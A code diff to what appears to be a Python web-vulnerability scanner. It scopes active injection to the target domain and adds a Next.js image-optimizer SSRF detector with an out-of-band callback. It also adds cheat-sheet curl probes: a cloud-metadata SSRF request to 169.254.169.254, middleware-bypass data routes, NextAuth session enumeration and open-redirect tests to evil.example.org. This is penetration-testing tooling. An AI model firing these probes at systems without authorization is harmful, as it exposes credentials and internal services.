@@ -293,7 +293,7 @@ except ImportError:
     console = _C()
 
 # ── Constants ─────────────────────────────────────────────────────────────────
-VERSION  = "5.6.0"
+VERSION  = "5.6.1"
 TIMEOUT  = 12
 UA = "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36"
 BROWSER_HEADERS = {
@@ -2124,21 +2124,41 @@ def active_param_targets(result: "ScanResult", scan_urls: list, base_url: str,
     Pulls from result.endpoints (wayback/JS), live hosts and scan URLs. When a
     host has mined param NAMES but no parameterised URL, synthesises test URLs so
     injection still has something to fire at."""
-    from urllib.parse import urlsplit
+    from urllib.parse import urlsplit, urljoin
     targets, seen = [], set()
 
+    # In-scope apex derived from the base URL, so ACTIVE injection never fires at a
+    # third-party host harvested from JS (e.g. adjara.atlassian.net), and a relative
+    # endpoint resolves against the real base instead of becoming a bogus FQDN.
+    _base = base_url if "://" in base_url else "https://" + base_url
+    tgt_host = urlsplit(_base).netloc.split("@")[-1].split(":")[0].lower()
+    apex = ".".join(tgt_host.split(".")[-2:]) if tgt_host.count(".") >= 1 else tgt_host
+
+    def _resolve(u):
+        """Absolute, in-scope URL for a candidate, or None to drop it."""
+        if not u:
+            return None
+        cand = u if u.startswith("http") else urljoin(_base.rstrip("/") + "/", u.lstrip("/"))
+        host = urlsplit(cand).netloc.split("@")[-1].split(":")[0].lower()
+        if "." not in host:                        # bogus host like 'api' — drop
+            return None
+        if not (host == tgt_host or host == apex or host.endswith("." + apex)):
+            return None                            # out of scope — never active-probe a third party
+        return cand
+
     def _add(u):
-        if not u or u in seen:
+        cand = _resolve(u)
+        if not cand or cand in seen:
             return
-        seen.add(u)
-        targets.append(u)
+        seen.add(cand)
+        targets.append(cand)
 
     # the explicit base/scan URLs first (a user-supplied --url may carry its own query)
     if "?" in base_url and "=" in base_url.split("?", 1)[1]:
         _add(base_url)
     for u in (result.endpoints or []):
         if "?" in u and "=" in u.split("?", 1)[1]:
-            _add(u if u.startswith("http") else "https://" + u.lstrip("/"))
+            _add(u)
     for u in scan_urls:
         if "?" in u and "=" in u.split("?", 1)[1]:
             _add(u)
@@ -2148,9 +2168,11 @@ def active_param_targets(result: "ScanResult", scan_urls: list, base_url: str,
         roots = list(dict.fromkeys([base_url] + scan_urls[:3]
                                    + [u for u in (result.endpoints or []) if "?" not in u][:5]))
         for root in roots[:4]:
-            root = root if root.startswith("http") else "https://" + root.lstrip("/")
+            rr = _resolve(root)
+            if not rr:
+                continue
             qs = "&".join(f"{p}=1" for p in mined[:8])
-            _add(f"{root}{'&' if '?' in root else '?'}{qs}")
+            _add(f"{rr}{'&' if '?' in rr else '?'}{qs}")
     return targets[:max_urls]
 
 
@@ -4359,6 +4381,55 @@ def detect_nextjs_middleware_bypass(url: str) -> list:
     return findings
 
 
+def detect_nextjs_image_ssrf(base_url: str, oob: str = "", active: bool = False) -> list:
+    """Next.js image-optimizer SSRF — `/_next/image?url=<attacker>`.
+
+    Next only fetches hosts in images.remotePatterns/domains; a misconfig that
+    accepts an arbitrary host makes the optimizer a server-side fetcher (reach
+    169.254.169.254 / internal services). Confirmed by a DIFFERENTIAL: an
+    allowlist-enforced instance answers 400 'url parameter is not allowed' — if a
+    clearly-foreign host is instead fetched (image bytes / upstream 5xx / redirect),
+    the allowlist is open. OOB (when provided) upgrades it to proof.
+    """
+    findings = []
+    root = base_url.rstrip("/")
+    probe = f"{root}/_next/image?url={quote('https://' + _rand_marker('img') + '.example.com/x.png', safe='')}&w=64&q=75"
+    try:
+        st, h, b = http_get(probe, follow=False, timeout=8)
+    except Exception:
+        return findings
+    body = (b[:500] or b"").decode("utf-8", "replace").lower()
+    ct = norm_headers(h).get("content-type", "")
+    if st in (400, 403) and ("not allowed" in body or "url" in body or "pattern" in body):
+        return findings                           # allowlist enforced → safe
+    looks_optimizer = ("image" in ct) or st in (200, 500, 502, 504, 301, 302, 307, 308)
+    if not looks_optimizer:
+        return findings                           # no optimizer here (generic 404 etc)
+    proof = (f"/_next/image fetched an arbitrary foreign host (status {st}, content-type "
+             f"'{ct or '-'}') instead of returning a 400 allowlist rejection.")
+    if active and oob:
+        marker = _rand_marker("imgssrf")
+        cb = oob.rstrip("/") + "/" + marker
+        if not cb.startswith("http"):
+            cb = "http://" + cb
+        try:
+            http_get(f"{root}/_next/image?url={quote(cb, safe='')}&w=64&q=75", timeout=10)
+        except Exception:
+            pass
+        proof += f" OOB callback injected (token {marker}) — a hit on your listener CONFIRMS the SSRF."
+    findings.append({
+        "severity": "Medium",
+        "category": "ssrf",
+        "title": "Next.js image optimizer SSRF — /_next/image proxies an arbitrary url",
+        "url": probe,
+        "evidence": (proof + " Point url at http://169.254.169.254/latest/meta-data/ (or an internal host) "
+                     "and show the proxied content / an OOB hit to prove impact."),
+        "command": f'curl -si "{probe}"   # 400 \'url not allowed\' = safe; a fetched image / 5xx / redirect = open',
+        "remediation": "Restrict images.remotePatterns/domains to an exact allowlist; keep Next.js patched.",
+    })
+    return findings
+
+
 def _ver_tuple(v: str):
     return tuple(int(x) for x in v.split(".")[:3])
 
@@ -5768,6 +5839,28 @@ done
 # Fixed in 15.2.3 / 14.2.25 / 13.5.9 / 12.3.5. (`--nextjs-bypass` auto-confirms this.)
 ```
 
+### Next.js data & image routes (middleware often skips these)
+```bash
+# __NEXT_DATA__ build id → the SSR-props JSON endpoint frequently BYPASSES middleware:
+BID=$(curl -s {base_url} | grep -o '"buildId":"[^"]*"' | cut -d'"' -f4)
+curl -si "{base_url}/_next/data/$BID/index.json"              # props without auth?
+# For a gated HTML route /dashboard, its data route may still answer:
+curl -si "{base_url}/_next/data/$BID/dashboard.json"
+# Image-optimizer SSRF (open allowlist):
+curl -si "{base_url}/_next/image?url=http://169.254.169.254/latest/meta-data/&w=64&q=75"
+#   400 'url parameter is not allowed' = safe · a fetch/5xx/redirect = SSRF-capable
+```
+
+### NextAuth (/api/auth/*) — if the app uses next-auth
+```bash
+curl -s {base_url}/api/auth/session      # leaks the session object unauth? (should be {{}})
+curl -s {base_url}/api/auth/providers    # provider + callback enumeration
+# Open redirect via callbackUrl (older next-auth): must land OFF-site to count
+curl -si "{base_url}/api/auth/signin?callbackUrl=https://evil.example.org"
+curl -si "{base_url}/login?callbackUrl=//evil.example.org"
+# CSRF-token + signin flow: /api/auth/csrf then POST /api/auth/callback/credentials
+```
+
 ### Web cache deception
 ```bash
 P={base_url}/account                       # a dynamic, per-user page
@@ -6063,7 +6156,10 @@ def main():
     if HAS_RICH:
         mods_on = [m for m in ["nuclei","js","s3","graphql","waf","ssrf","ssti","open_redirect",
                                "proto_pollution","cache_poison","lib_versions","idor","race",
-                               "lfi_xxe","cve","idn","wayback","param_mine"] if getattr(args,m,False)]
+                               "lfi_xxe","cve","idn","wayback","param_mine",
+                               "access_bypass","tls_downgrade","xss","nextjs_bypass",
+                               "nosqli_auth","mass_assign","oauth_test","aspnet"]
+                   if getattr(args,m,False)]
         warn = (f"\n[bold yellow]⚠ Active/injection modules enabled:[/bold yellow] {', '.join(injection_on)}"
                 if injection_on else "")
         console.print(Panel(
@@ -6249,9 +6345,9 @@ def main():
             all_findings.append(af)
 
     # 9c. Content discovery — hidden folders/files per host + secret extraction
+    cd_forbidden = []   # discovered 401/403 paths — reused by access-bypass + Next.js bypass
     if getattr(args, "content", False):
         console.print("\n[bold]9c. Content Discovery (hidden folders/files)[/bold]" if HAS_RICH else "\n9c. Content Discovery")
-        cd_forbidden = []
         for url in cov_hosts:
             res = discover_content(url)
             for cf in res["findings"]:
@@ -6370,11 +6466,17 @@ def main():
                       if HAS_RICH else "\n17d-ii. Next.js Middleware Bypass")
         _NEXT_GATED_PATHS = ["/dashboard", "/admin", "/account", "/settings", "/profile",
                              "/api/me", "/api/user", "/app", "/home", "/api/auth/session"]
-        mw_candidates = list(dict.fromkeys(cov_hosts + [lh["url"] for lh in live]))
+        # The REAL gated routes are the 401/403 paths content discovery already found —
+        # feed those first, then host roots, then the common-name guesses.
+        mw_candidates = list(dict.fromkeys(
+            list(cd_forbidden) + cov_hosts + [lh["url"] for lh in live]))
         for _h in cov_hosts[:3]:
             mw_candidates += [_h.rstrip("/") + p for p in _NEXT_GATED_PATHS]
-        for url in list(dict.fromkeys(mw_candidates))[:48]:
+        for url in list(dict.fromkeys(mw_candidates))[:80]:
             for nf in detect_nextjs_middleware_bypass(url): all_findings.append(nf)
+        for _h in cov_hosts[:3]:
+            for isf in detect_nextjs_image_ssrf(_h, oob=args.oob, active=args.active):
+                all_findings.append(isf)
 
     # 17e. HTTPS → cleartext HTTP downgrade
     if getattr(args, "tls_downgrade", False):
